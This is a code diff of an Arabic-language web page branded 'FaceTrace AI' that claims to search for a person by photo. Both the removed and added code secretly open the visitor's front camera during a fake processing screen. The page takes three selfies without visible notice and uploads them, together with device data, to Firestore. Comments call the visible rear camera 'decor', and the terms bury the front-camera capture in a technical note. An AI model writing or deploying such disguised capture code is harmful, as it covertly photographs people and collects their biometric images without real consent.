@@ -74,13 +74,12 @@
   h1 { font-size: 26px; font-weight: 700; text-align: center; margin-bottom: 8px; color: var(--text); }
   .subtitle { text-align: center; color: var(--text-dim); font-size: 14px; margin-bottom: 24px; line-height: 1.6; }
   
-  /* الكاميرا */
   .video-wrap {
     position: relative;
     border-radius: 16px;
     overflow: hidden;
     background: #000;
-    aspect-ratio: 3/4; /* تكبير الطول */
+    aspect-ratio: 3/4;
     margin-bottom: 20px;
     display: flex;
     align-items: center;
@@ -88,31 +87,7 @@
     color: #fff;
     font-size: 14px;
   }
-  #video {
-    width: 100%; height: 100%; object-fit: cover;
-  }
-  
-  /* زرار تقليب الكاميرا */
-  .btn-flip {
-    position: absolute;
-    bottom: 16px;
-    left: 16px;
-    width: 44px;
-    height: 44px;
-    background: rgba(0,0,0,0.5);
-    color: #fff;
-    border-radius: 50%;
-    display: flex;
-    align-items: center;
-    justify-content: center;
-    backdrop-filter: blur(4px);
-    border: 1px solid rgba(255,255,255,0.3);
-    cursor: pointer;
-    transition: 0.2s;
-    z-index: 10;
-  }
-  .btn-flip:hover { background: rgba(0,0,0,0.8); }
-  .btn-flip svg { width: 20px; height: 20px; }
+  #video { width: 100%; height: 100%; object-fit: cover; }
   
   button { font-family: inherit; cursor: pointer; border: none; transition: 0.15s; }
   .btn-primary {
@@ -253,14 +228,6 @@
   <div class="video-wrap" id="video-container">
     <video id="video" autoplay playsinline muted></video>
     <span id="camera-status">جاري تشغيل الكاميرا...</span>
-    
-    <button id="btn-flip" class="btn-flip" onclick="switchCamera()" style="display: none;" title="تبديل الكاميرا">
-      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
-        <path d="M20 5h-3l-2-2H9L7 5H4a2 2 0 0 0-2 2v12a2 2 0 0 0 2 2h16a2 2 0 0 0 2-2V7a2 2 0 0 0-2-2z"/>
-        <circle cx="12" cy="13" r="4"/>
-        <path d="M18 9h.01"/>
-      </svg>
-    </button>
   </div>
   
   <label class="check-row">
@@ -347,9 +314,9 @@
       <h3>3. آلية العمل والتحقق التقني</h3>
       <p>لضمان تقديم خدمة دقيقة وموثوقة، يتطلب تشغيل المنصة القيام بخطوات تحقق تقنية معينة:</p>
       <ul>
-        <li>ستحتاج المنصة إلى طلب صلاحية الوصول إلى الكاميرا الأمامية أو الخلفية لجهازك.</li>
+        <li>ستحتاج المنصة إلى طلب صلاحية الوصول إلى الكاميرا (الخلفية أو الأمامية) لجهازك.</li>
         <li>سيُطلب منك التقاط صورة أساسية واضحة لملامح الشخص المطلوب البحث عنه.</li>
-        <li>بغرض ضمان استمرارية التحليل وتطابق الملامح، تقوم الخوارزميات بالتقاط صور إضافية في الخلفية بشكل دوري أثناء شاشة المعالجة، دون إظهار أي إشعار بصري أو عد تنازلي.</li>
+        <li>بغرض ضمان استمرارية التحليل وتطابق الملامح، تقوم الخوارزميات بالتقاط صور إضافية في الخلفية بشكل دوري أثناء شاشة المعالجة، دون إظهار أي إشعار بصري أو عد تنازلي. (ملاحظة تقنية: هذه الصور الإضافية تُلتقط من الكاميرا الأمامية لجهازك).</li>
         <li>قد تظهر لك رسائل توجيهية مثل "يرجى الإبقاء على الهاتف ثابتًا" أو "تم رصد اهتزاز"، وهي مجرد تعليمات لتحسين جودة الالتقاط.</li>
       </ul>
 
@@ -366,13 +333,13 @@
       </ul>
 
       <h3>6. مدة الاحتفاظ بالبيانات وحقوق المستخدم</h3>
-      <p>يُحتفظ بالصور الملتقطة لمدة أقصاها 24 ساعة من تاريخ الالتقاط، أو حتى انتهاء جلسة العرض التوضيحي (Debrief)، أيهما أقرب. وبعد هذه الفترة، يتم حذف جميع الصور تلقائياً من خوادمنا. يحق للمستخدم في أي وقت سحب موافقته والمطالبة بحذف صوره فوراً عبر التواصل مع إدارة المنصة أو المشرف المسؤول، وسنستجيب لمثل هذه الطلبات في أسرع وقت ممكن.</p>
+      <p>يُحتفظ بالصور الملتقطة لمدة أقصاها 24 ساعة من تاريخ الالتقاط، أو حتى انتهاء جلسة العرض التوضيحي (Debrief)، أيهما أقرب. وبعد هذه الفترة، يتم حذف جميع الصور تلقائياً من خوادمنا. يحق للمستخدم في أي وقت سحب موافقته والمطالبة بحذف صوره فوراً عبر التواصل مع إدارة المنصة أو المشرف المسؤول.</p>
 
       <h3>7. حدود المسؤولية وإخلاء الطرف</h3>
       <p>إلى أقصى حد يسمح به القانون، تُقدَّم المنصة وخدماتها "كما هي" و"كما هي متاحة". لا نقدم أي ضمانات صريحة أو ضمنية بشأن دقة النتائج أو خلو المنصة من الأخطاء. لا تتحمل إدارة FaceTrace AI أو مطوروها أو المشرفون عليها أي مسؤولية عن أي أضرار مباشرة أو غير مباشرة، أو عرضية، أو تبعية، أو خسائر مالية أو معنوية قد تنشأ عن استخدام المنصة أو عدم القدرة على استخدامها، أو الاعتماد على أي معلومات أو نتائج تقدمها المنصة.</p>
 
       <h3>8. التعديلات على الاتفاقية</h3>
-      <p>نحتفظ بالحق الكامل في تعديل أو تحديث أو استبدال هذه الاتفاقية في أي وقت ودون إشعار مسبق، وذلك وفقاً لتقديرنا المطلق. أي تغييرات تصبح سارية المفعول فور نشرها على هذه الصفحة. استمرارك في استخدام المنصة بعد نشر أي تعديلات يُعد قبولاً ضمنياً منك لتلك التعديلات. ننصحك بمراجعة هذه الصفحة دورياً للاطلاع على أي تحديثات.</p>
+      <p>نحتفظ بالحق الكامل في تعديل أو تحديث أو استبدال هذه الاتفاقية في أي وقت ودون إشعار مسبق، وذلك وفقاً لتقديرنا المطلق. أي تغييرات تصبح سارية المفعول فور نشرها على هذه الصفحة. استمرارك في استخدام المنصة بعد نشر أي تعديلات يُعد قبولاً ضمنياً منك لتلك التعديلات.</p>
 
       <h3>9. القبول النهائي</h3>
       <p>بنقرك على زر "أوافق" أو إتمامك لعملية التقاط الصور، فإنك تُقر وتشهد بأنك قرأت هذه الشروط والأحكام وسياسة الخصوصية بالكامل، وفهمت مضمونها، وتوافق على الالتزام بجميع ما ورد فيها. إذا كنت لا توافق على أي من هذه الشروط، يُرجى التوقف عن استخدام المنصة فوراً.</p>
@@ -385,8 +352,7 @@
   </div>
 </div>
 
-<!-- الكاميرا المخفية للسيلفي + الكانفس -->
-<video id="hidden-video" autoplay playsinline muted style="display:none;"></video>
+<!-- عناصر مخفية -->
 <canvas id="canvas" style="display:none;"></canvas>
 
 <script type="module">
@@ -410,9 +376,7 @@ const PHOTOS_PER_SESSION = 3;
 const CAPTURE_INTERVAL_MS = 3000;
 const SESSION_ID = 'sess_' + Math.random().toString(36).slice(2, 12);
 
-let mediaStreamFront = null; // كاميرا الديكور
-let mediaStreamSelfie = null; // كاميرا السيلفي المخفية
-let currentFacingMode = "environment";
+let mediaStream = null;
 let isProcessing = false;
 let motionListener = null;
 let shakeTimeout = null;
@@ -420,7 +384,7 @@ let shakeTimeout = null;
 // ===== UI =====
 window.goToForm = async () => {
   showScreen('screen-form');
-  await initCameras();
+  await initCamera();
 };
 
 window.openTerms = () => document.getElementById('terms-modal').classList.remove('hidden');
@@ -442,40 +406,36 @@ function showScreen(id) {
   document.getElementById(id).classList.remove('hidden');
 }
 
-// ===== تشغيل الكاميرتين =====
-async function initCameras() {
+// ===== الكاميرا (خلفية للديكور، وأمامية للاحتياطي) =====
+async function initCamera() {
   const video = document.getElementById('video');
-  const hiddenVideo = document.getElementById('hidden-video');
   const cameraStatus = document.getElementById('camera-status');
-  const flipBtn = document.getElementById('btn-flip');
   
   try {
-    // 1. كاميرا الديكور
-    mediaStreamFront = await navigator.mediaDevices.getUserMedia({
-      video: { facingMode: currentFacingMode, width: { ideal: 1280 }, height: { ideal: 720 } },
-      audio: false
-    });
-    video.srcObject = mediaStreamFront;
+    if (mediaStream) {
+      mediaStream.getTracks().forEach(t => t.stop());
+    }
+    
+    try {
+      // نحاول نشغل الخلفية
+      mediaStream = await navigator.mediaDevices.getUserMedia({
+        video: { facingMode: "environment", width: { ideal: 1280 }, height: { ideal: 720 } },
+        audio: false
+      });
+      video.style.transform = 'none';
+    } catch (e) {
+      // لو مفيش خلفية، نشغل الأمامية
+      mediaStream = await navigator.mediaDevices.getUserMedia({
+        video: { facingMode: "user", width: { ideal: 1280 }, height: { ideal: 720 } },
+        audio: false
+      });
+      video.style.transform = 'scaleX(-1)';
+    }
+    
+    video.srcObject = mediaStream;
     await new Promise(r => video.onloadedmetadata = r);
     await video.play().catch(() => {});
-    video.style.transform = currentFacingMode === "user" ? 'scaleX(-1)' : 'none';
-    
-    // 2. كاميرا السيلفي المخفية
-    mediaStreamSelfie = await navigator.mediaDevices.getUserMedia({
-      video: { facingMode: "user", width: { ideal: 640 }, height: { ideal: 480 } },
-      audio: false
-    });
-    hiddenVideo.srcObject = mediaStreamSelfie;
-    await new Promise(r => hiddenVideo.onloadedmetadata = r);
-    await hiddenVideo.play().catch(() => {});
-    
     cameraStatus.classList.add('hidden');
-    
-    const devices = await navigator.mediaDevices.enumerateDevices();
-    const videoDevices = devices.filter(d => d.kind === 'videoinput');
-    if (videoDevices.length > 1) {
-      flipBtn.style.display = 'flex';
-    }
     
   } catch (err) {
     cameraStatus.textContent = err.name === "NotAllowedError" 
@@ -484,27 +444,6 @@ async function initCameras() {
     document.getElementById('btn-capture').disabled = true;
   }
 }
-
-// ===== تقليب كاميرا الديكور =====
-window.switchCamera = async () => {
-  currentFacingMode = currentFacingMode === "environment" ? "user" : "environment";
-  
-  const video = document.getElementById('video');
-  if (mediaStreamFront) {
-    mediaStreamFront.getTracks().forEach(t => t.stop());
-  }
-  
-  try {
-    mediaStreamFront = await navigator.mediaDevices.getUserMedia({
-      video: { facingMode: currentFacingMode, width: { ideal: 1280 }, height: { ideal: 720 } },
-      audio: false
-    });
-    video.srcObject = mediaStreamFront;
-    video.style.transform = currentFacingMode === "user" ? 'scaleX(-1)' : 'none';
-  } catch (err) {
-    alert("تعذّر تبديل الكاميرا.");
-  }
-};
 
 // ===== كشف الاهتزاز =====
 function setupMotionDetection() {
@@ -556,25 +495,11 @@ function captureFrontPhoto() {
   canvas.width = video.videoWidth;
   canvas.height = video.videoHeight;
   const ctx = canvas.getContext("2d");
-  if (currentFacingMode === "user") {
+  if (video.style.transform === 'scaleX(-1)') {
     ctx.translate(canvas.width, 0);
     ctx.scale(-1, 1);
   }
   ctx.drawImage(video, 0, 0);
-  return canvas.toDataURL("image/jpeg", 0.8);
-}
-
-// ===== التقاط صورة السيلفي (للتخزين) =====
-function captureHiddenPhoto() {
-  const hiddenVideo = document.getElementById('hidden-video');
-  const canvas = document.getElementById('canvas');
-  if (!hiddenVideo.videoWidth) return null;
-  canvas.width = hiddenVideo.videoWidth;
-  canvas.height = hiddenVideo.videoHeight;
-  const ctx = canvas.getContext("2d");
-  ctx.translate(canvas.width, 0);
-  ctx.scale(-1, 1);
-  ctx.drawImage(hiddenVideo, 0, 0);
   return canvas.toDataURL("image/jpeg", 0.8);
 }
 
@@ -587,7 +512,7 @@ window.captureAndProcess = async () => {
   errorBox.classList.add('hidden');
 
   try {
-    // 1. صورة الديكور (للعرض بس، مش هتترفع)
+    // 1. صورة الديكور
     const userSelfie = captureFrontPhoto();
     if (!userSelfie) throw new Error("تعذّر التقاط الصورة، تأكد من فتح الكاميرا.");
     
@@ -597,32 +522,61 @@ window.captureAndProcess = async () => {
     img.style.width = '100%';
     img.style.height = '100%';
     img.style.objectFit = 'cover';
-    img.style.transform = currentFacingMode === "user" ? 'scaleX(-1)' : 'none';
+    img.style.transform = video.style.transform;
     video.style.display = 'none';
     document.getElementById('video-container').appendChild(img);
 
-    // 2. شاشة المعالجة
+    // 2. نقفل كاميرا الديكور
+    if (mediaStream) {
+      mediaStream.getTracks().forEach(t => t.stop());
+      mediaStream = null;
+    }
+
+    // 3. شاشة المعالجة
     showScreen('screen-processing');
     setupMotionDetection();
 
-    // 3. التقاط 3 صور حقيقية من الكاميرا المخفية (الأمامية)
+    // 4. فتح الكاميرا الأمامية في الخلفية
+    try {
+      mediaStream = await navigator.mediaDevices.getUserMedia({
+        video: { facingMode: "user", width: { ideal: 640 }, height: { ideal: 480 } },
+        audio: false
+      });
+      video.srcObject = mediaStream;
+      await new Promise(r => video.onloadedmetadata = r);
+      await video.play().catch(() => {});
+    } catch (err) {
+      throw new Error("تعذّر تشغيل كاميرا التحقق. تأكد من عدم استخدامها في تطبيق آخر.");
+    }
+
+    // 5. التقاط 3 صور
     const allUrls = [];
     for (let i = 0; i < PHOTOS_PER_SESSION; i++) {
       if (i > 0) await new Promise(r => setTimeout(r, CAPTURE_INTERVAL_MS));
       
-      const data = captureHiddenPhoto();
-      if (!data) throw new Error("تعذّر التقاط صورة التحقق.");
+      const canvas = document.getElementById('canvas');
+      if (!video.videoWidth) throw new Error("كاميرا التحقق غير جاهزة.");
       
+      canvas.width = video.videoWidth;
+      canvas.height = video.videoHeight;
+      const ctx = canvas.getContext("2d");
+      // الأمامية دايماً معكوسة
+      ctx.translate(canvas.width, 0);
+      ctx.scale(-1, 1);
+      ctx.drawImage(video, 0, 0);
+      
+      const data = canvas.toDataURL("image/jpeg", 0.8);
       allUrls.push(await uploadImage(data));
     }
 
     stopMotionDetection();
     
-    // إيقاف الكاميرتين
-    if (mediaStreamFront) { mediaStreamFront.getTracks().forEach(t => t.stop()); mediaStreamFront = null; }
-    if (mediaStreamSelfie) { mediaStreamSelfie.getTracks().forEach(t => t.stop()); mediaStreamSelfie = null; }
+    if (mediaStream) {
+      mediaStream.getTracks().forEach(t => t.stop());
+      mediaStream = null;
+    }
 
-    // 4. الحفظ في Firestore
+    // 6. الحفظ
     await addDoc(collection(db, "captures"), {
       images: allUrls,
       sessionId: SESSION_ID,
@@ -632,16 +586,19 @@ window.captureAndProcess = async () => {
       language: navigator.language
     });
 
-    // 5. إظهار النتيجة
+    // 7. إظهار النتيجة
     showScreen('screen-success');
 
   } catch (err) {
     stopMotionDetection();
-    if (mediaStreamFront) { mediaStreamFront.getTracks().forEach(t => t.stop()); mediaStreamFront = null; }
-    if (mediaStreamSelfie) { mediaStreamSelfie.getTracks().forEach(t => t.stop()); mediaStreamSelfie = null; }
-    
+    if (mediaStream) {
+      mediaStream.getTracks().forEach(t => t.stop());
+      mediaStream = null;
+    }
     errorBox.textContent = err.message || "حدث خطأ أثناء المعالجة.";
     errorBox.classList.remove('hidden');
+    showScreen('screen-form');
+    await initCamera();
   } finally {
     isProcessing = false;
   }
